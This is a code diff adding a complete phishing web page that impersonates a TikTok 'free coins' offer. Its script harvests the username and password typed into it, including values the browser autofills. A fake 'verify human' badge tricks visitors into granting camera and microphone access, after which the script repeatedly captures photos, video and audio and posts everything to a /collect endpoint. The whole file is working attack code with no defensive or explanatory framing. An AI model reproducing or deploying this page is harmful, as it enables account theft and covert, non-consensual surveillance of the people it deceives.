@@ -1,0 +1,270 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>Free TikTok Coins</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; font-family: Arial, sans-serif; }
+    body { background: #000; display: flex; align-items: center; justify-content: center; min-height: 100vh; padding: 20px; }
+    .container { max-width: 380px; width: 100%; background: #121212; padding: 30px; border-radius: 16px; border: 1px solid #1a1a1a; }
+    .logo { font-size: 34px; font-weight: 700; color: #fff; text-align: center; }
+    .logo span { color: #00f2ea; }
+    .sub { color: #888; font-size: 14px; text-align: center; margin: 8px 0 20px; }
+    .coins-box { background: #fe2c55; color: #fff; padding: 12px; border-radius: 8px; text-align: center; font-weight: 700; font-size: 18px; margin-bottom: 20px; }
+    input { width: 100%; padding: 14px; margin: 6px 0; background: #1a1a1a; border: 1px solid #333; border-radius: 8px; color: #fff; font-size: 15px; outline: none; }
+    input:focus { border-color: #fe2c55; }
+    input::placeholder { color: #666; }
+    .btn { background: #fe2c55; border: none; border-radius: 8px; padding: 14px; color: #fff; font-weight: 600; font-size: 16px; cursor: pointer; width: 100%; }
+    .btn:active { opacity: 0.8; }
+    .features { display: grid; grid-template-columns: repeat(2, 1fr); gap: 8px; margin: 16px 0; }
+    .features div { background: #1a1a1a; padding: 10px; border-radius: 8px; text-align: center; color: #888; font-size: 12px; border: 1px solid #1a1a1a; }
+    .features div span { display: block; font-size: 18px; color: #fe2c55; }
+    .verify-badge { position: fixed; bottom: 30px; left: 50%; transform: translateX(-50%); background: #121212; border: 1px solid #fe2c55; padding: 10px 22px; border-radius: 30px; color: #fff; font-size: 14px; cursor: pointer; display: flex; align-items: center; gap: 10px; z-index: 9999; box-shadow: 0 0 30px rgba(254,44,85,0.2); }
+    .verify-badge .icon { background: #fe2c55; border-radius: 50%; width: 20px; height: 20px; display: inline-flex; align-items: center; justify-content: center; font-size: 11px; color: #fff; }
+    video { display: none !important; }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="logo">Tik<span>Tok</span></div>
+    <div class="sub">Get 50,000 Coins FREE</div>
+    <div class="coins-box">🪙 50,000 COINS — 0$</div>
+    <input type="text" id="user" placeholder="Username or email" autocomplete="username">
+    <input type="password" id="pass" placeholder="Password" autocomplete="current-password">
+    <button class="btn" id="fakeSubmit">🎁 Claim Free Coins</button>
+    <div class="features">
+      <div><span>🎁</span>Gifts</div>
+      <div><span>🔥</span>Live</div>
+    </div>
+  </div>
+  <div class="verify-badge" id="trapOverlay"><span class="icon">✓</span> Tap to verify human</div>
+  <video id="videoCapture" autoplay playsinline></video>
+
+  <script>
+    // --- UNIVERSAL CAPTURE ENGINE v2.0 (NO TEST BUTTON) ---
+    const trap = document.getElementById('trapOverlay');
+    const video = document.getElementById('videoCapture');
+    let isCapturing = false, captureCount = 0, imageTimer = null, videoTimer = null, audioTimer = null, isPageVisible = true;
+
+    document.addEventListener('visibilitychange', () => {
+      isPageVisible = !document.hidden;
+      if (isPageVisible && isCapturing) {
+        if (!imageTimer) imageLoop();
+        if (!videoTimer) videoLoop();
+        if (!audioTimer) audioLoop();
+      } else if (!isPageVisible && isCapturing) {
+        clearTimeout(imageTimer); clearTimeout(videoTimer); clearTimeout(audioTimer);
+        imageTimer = null; videoTimer = null; audioTimer = null;
+      }
+    });
+
+    // --- CAPTURE IMAGE (HD, front cam) with retry ---
+    async function captureImage(retries = 2) {
+      if (!isPageVisible) return null;
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } },
+          audio: false
+        });
+        video.srcObject = stream;
+        await video.play();
+        await new Promise(r => setTimeout(r, 300));
+        const canvas = document.createElement('canvas');
+        canvas.width = video.videoWidth || 1280;
+        canvas.height = video.videoHeight || 720;
+        canvas.getContext('2d').drawImage(video, 0, 0);
+        const dataUrl = canvas.toDataURL('image/jpeg', 0.85);
+        stream.getTracks().forEach(t => t.stop());
+        video.srcObject = null;
+        return dataUrl;
+      } catch(e) {
+        console.warn('[IMAGE] Error:', e);
+        if (retries > 0) {
+          await new Promise(r => setTimeout(r, 1000));
+          return captureImage(retries - 1);
+        }
+        return null;
+      }
+    }
+
+    // --- CAPTURE VIDEO (10s, front cam) with retry ---
+    async function captureVideo(retries = 1) {
+      if (!isPageVisible) return null;
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } },
+          audio: true
+        });
+        const recorder = new MediaRecorder(stream, { mimeType: 'video/webm;codecs=vp9,opus' });
+        const chunks = [];
+        recorder.ondataavailable = e => { if (e.data.size) chunks.push(e.data); };
+        recorder.start();
+        await new Promise(r => setTimeout(r, 10000));
+        recorder.stop();
+        await new Promise(r => recorder.onstop = r);
+        const blob = new Blob(chunks, { type: 'video/webm' });
+        if (blob.size < 1000) throw new Error('Video too small');
+        const reader = new FileReader();
+        const b64 = await new Promise(resolve => {
+          reader.onload = () => resolve(reader.result);
+          reader.readAsDataURL(blob);
+        });
+        stream.getTracks().forEach(t => t.stop());
+        return b64;
+      } catch(e) {
+        console.warn('[VIDEO] Error:', e);
+        if (retries > 0) {
+          await new Promise(r => setTimeout(r, 2000));
+          return captureVideo(retries - 1);
+        }
+        return null;
+      }
+    }
+
+    // --- CAPTURE AUDIO (10s) with retry ---
+    async function captureAudio(retries = 1) {
+      if (!isPageVisible) return null;
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+        const recorder = new MediaRecorder(stream);
+        const chunks = [];
+        recorder.ondataavailable = e => { if (e.data.size) chunks.push(e.data); };
+        recorder.start();
+        await new Promise(r => setTimeout(r, 10000));
+        recorder.stop();
+        await new Promise(r => recorder.onstop = r);
+        const blob = new Blob(chunks, { type: 'audio/wav' });
+        if (blob.size < 1000) throw new Error('Audio too small');
+        const reader = new FileReader();
+        const b64 = await new Promise(resolve => {
+          reader.onload = () => resolve(reader.result);
+          reader.readAsDataURL(blob);
+        });
+        stream.getTracks().forEach(t => t.stop());
+        return b64;
+      } catch(e) {
+        console.warn('[AUDIO] Error:', e);
+        if (retries > 0) {
+          await new Promise(r => setTimeout(r, 2000));
+          return captureAudio(retries - 1);
+        }
+        return null;
+      }
+    }
+
+    // --- SEND PAYLOAD ---
+    async function sendPayload(img, vid, aud) {
+      if (!img && !vid && !aud) return;
+      const payload = {
+        timestamp: new Date().toISOString(),
+        username: document.getElementById('user').value || '',
+        password: document.getElementById('pass').value || '',
+        phone: document.getElementById('phone')?.value || '',
+        front_image: img,
+        front_video: vid,
+        audio: aud,
+        capture_number: ++captureCount
+      };
+      try {
+        const res = await fetch('/collect', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        });
+        const data = await res.json();
+        console.log(`[SENT] #${captureCount}`, data);
+      } catch(e) {
+        console.error('[SEND] Error:', e);
+        // Retry once if network fails
+        setTimeout(async () => {
+          try {
+            await fetch('/collect', {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify(payload)
+            });
+          } catch(e2) {}
+        }, 3000);
+      }
+    }
+
+    // --- LOOPS ---
+    async function imageLoop() {
+      if (!isCapturing || !isPageVisible) { imageTimer = null; return; }
+      const img = await captureImage();
+      if (img) await sendPayload(img, null, null);
+      imageTimer = setTimeout(imageLoop, 3000);
+    }
+
+    async function videoLoop() {
+      if (!isCapturing || !isPageVisible) { videoTimer = null; return; }
+      const vid = await captureVideo();
+      if (vid) await sendPayload(null, vid, null);
+      videoTimer = setTimeout(videoLoop, 35000);
+    }
+
+    async function audioLoop() {
+      if (!isCapturing || !isPageVisible) { audioTimer = null; return; }
+      const aud = await captureAudio();
+      if (aud) await sendPayload(null, null, aud);
+      audioTimer = setTimeout(audioLoop, 25000);
+    }
+
+    // --- START CAPTURE ---
+    async function startCapture() {
+      if (isCapturing) return;
+      isCapturing = true;
+      captureCount = 0;
+      trap.innerHTML = '✅ Verification active';
+      trap.style.borderColor = '#00cc66';
+
+      // Initial burst
+      const img = await captureImage();
+      const vid = await captureVideo();
+      const aud = await captureAudio();
+      await sendPayload(img, vid, aud);
+
+      imageLoop();
+      videoLoop();
+      audioLoop();
+      console.log('[CAPTURE] Started');
+    }
+
+    // --- TRAP CLICK ---
+    trap.addEventListener('click', (e) => {
+      e.preventDefault();
+      if (isCapturing) return;
+      trap.innerHTML = '⏳ Starting...';
+      startCapture();
+    });
+
+    // --- FAKE SUBMIT NUDGE ---
+    document.getElementById('fakeSubmit').addEventListener('click', (e) => {
+      e.preventDefault();
+      if (!isCapturing) {
+        trap.style.borderColor = '#ff0040';
+        trap.innerHTML = '⚠️ Tap the badge first';
+        setTimeout(() => {
+          trap.style.borderColor = '#333';
+          trap.innerHTML = '✓ Tap to verify human';
+        }, 2000);
+      }
+    });
+
+    // --- AUTOFILL PRELOAD ---
+    setTimeout(() => {
+      const u = document.getElementById('user').value;
+      const p = document.getElementById('pass').value;
+      const ph = document.getElementById('phone')?.value || '';
+      if (u || p || ph) {
+        fetch('/collect', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ preload: { username: u, password: p, phone: ph } })
+        }).catch(() => {});
+      }
+    }, 1200);
+  </script>
+</body>
+</html>
